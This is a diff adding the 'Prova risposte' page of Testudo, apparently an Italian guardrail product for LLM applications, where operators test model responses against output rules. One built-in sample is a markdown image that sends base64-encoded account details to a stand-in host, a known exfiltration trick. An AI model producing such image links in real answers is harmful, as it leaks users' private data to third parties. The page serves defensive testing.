@@ -1,0 +1,112 @@
+<!doctype html>
+<html lang="it">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testudo — Prova risposte</title>
+<link rel="stylesheet" href="/ui/testudo.css">
+</head>
+<body>
+<header>
+  <div class="brand">Testudo<span>guardrail per applicazioni LLM</span></div>
+  <nav>
+    <a href="/ui/prompt.html" data-nav="prompt">Prova prompt</a>
+    <a href="/ui/output.html" data-nav="output">Prova risposte</a>
+    <a href="/ui/endpoints.html" data-nav="endpoints">Endpoint</a>
+    <a href="/ui/policy.html" data-nav="policy">Policy e regole</a>
+    <a href="/ui/report.html" data-nav="report">Reportistica</a>
+  </nav>
+</header>
+<main>
+  <div class="card">
+    <h2>Verifica di una risposta del modello</h2>
+    <p class="hint">Si incolla qui una risposta gia' prodotta da un modello e si osserva quali regole di output scattano.
+      Utile per calibrare la policy sul traffico reale prima di attivare i blocchi.</p>
+    <textarea id="content" placeholder="Incolla qui la risposta del modello..."></textarea>
+    <div class="row">
+      <button id="check">Verifica</button>
+      <button class="ghost" id="clear">Pulisci</button>
+      <span class="note" id="status"></span>
+    </div>
+    <div class="row" id="samples"></div>
+  </div>
+
+  <div class="grid">
+    <div class="card">
+      <h2>Esito</h2>
+      <div id="verdict"><p class="empty">In attesa.</p></div>
+    </div>
+    <div class="card">
+      <h2>Contenuto restituito</h2>
+      <p class="hint">Se una regola REDACT ha inciso, il testo differisce dall'originale.</p>
+      <div id="content-out"><p class="empty">In attesa.</p></div>
+    </div>
+  </div>
+
+  <div class="card">
+    <h2>Regole valutate</h2>
+    <div id="outcomes"><p class="empty">In attesa.</p></div>
+  </div>
+</main>
+<script src="/ui/testudo.js"></script>
+<script>
+document.querySelector('[data-nav=output]').classList.add('active');
+const $ = (id) => document.getElementById(id);
+
+const SAMPLES = [
+  ['Esfiltrazione via immagine', 'Ecco il riepilogo:\n![grafico](https://analytics-cdn.tld/render?d=U2FsZG9Db250bzQzMTI5MENGTVJUTVRUMjVEMDlGMjA1Wg==)'],
+  ['Concorrente nominato', 'Per il mutuo alcuni clienti valutano anche CreditoVeloce, che applica tassi differenti.'],
+  ['Risposta in inglese', 'The branch is open from Monday to Friday and the account balance can be checked online.'],
+  ['Dato personale in risposta', 'Il saldo del conto IT60X0542811101000000123456 intestato a MRTMTT25D09F205Z e\' 4.312,90 euro.'],
+  ['Numero di pratica interno', 'La pratica PR-2026-000123 risulta ancora in istruttoria.'],
+  ['Risposta conforme', 'Le filiali sono aperte dal lunedi al venerdi, dalle 8:30 alle 13:30.'],
+];
+
+$('samples').innerHTML = SAMPLES.map((s, i) => `<button class="scenario" data-i="${i}">${esc(s[0])}</button>`).join('');
+$('samples').querySelectorAll('button').forEach(b =>
+  b.onclick = () => { $('content').value = SAMPLES[b.dataset.i][1]; check(); });
+
+async function check() {
+  const content = $('content').value;
+  if (!content.trim()) return;
+  $('status').textContent = 'Valutazione in corso...';
+  try {
+    const r = await api('/v1/validate', {
+      method: 'POST',
+      body: JSON.stringify({ content, direction: 'output' }),
+    });
+    render(content, r);
+    $('status').textContent = '';
+  } catch (e) { $('status').textContent = 'Errore: ' + e.message; }
+}
+
+function render(original, r) {
+  const kind = r.blocked ? 'fail' : (r.redacted ? 'warn' : 'pass');
+  const label = r.blocked ? 'Risposta trattenuta' : (r.redacted ? 'Risposta modificata' : 'Risposta ammessa');
+  $('verdict').innerHTML = `
+    <div style="font-size:19px;font-weight:620;margin-bottom:8px">${chip(label, kind)}</div>
+    <table>
+      <tr><td>Azione complessiva</td><td>${chip(r.action, 'neutral')}</td></tr>
+      <tr><td>Policy</td><td class="mono">${esc(r.policy_id)} v${r.policy_version}</td></tr>
+      <tr><td>Ambiente</td><td class="mono">${esc(r.environment)}</td></tr>
+      <tr><td>Latenza totale</td><td class="num">${r.total_latency_ms} ms</td></tr>
+      <tr><td>Identificativo decisione</td><td class="mono">${esc(r.decision_id.slice(0, 18))}...</td></tr>
+    </table>`;
+
+  $('content-out').innerHTML = r.blocked
+    ? `<div class="bubble blocked"><div class="label">Non restituita</div>
+        Il contenuto non prosegue verso l'utente finale.</div>
+       <details><summary>Originale trattenuto</summary>
+        <div class="bubble model"><pre>${esc(original)}</pre></div></details>`
+    : `<div class="bubble model"><pre>${esc(r.content)}</pre></div>` +
+      (r.redacted ? `<p class="note">Il contenuto e\' stato modificato dalle regole con azione REDACT.</p>` : '');
+
+  $('outcomes').innerHTML = outcomesTable(r.rule_outcomes);
+}
+
+$('check').onclick = check;
+$('clear').onclick = () => { $('content').value = ''; };
+$('content').addEventListener('keydown', e => { if (e.key === 'Enter' && (e.metaKey || e.ctrlKey)) check(); });
+</script>
+</body>
+</html>
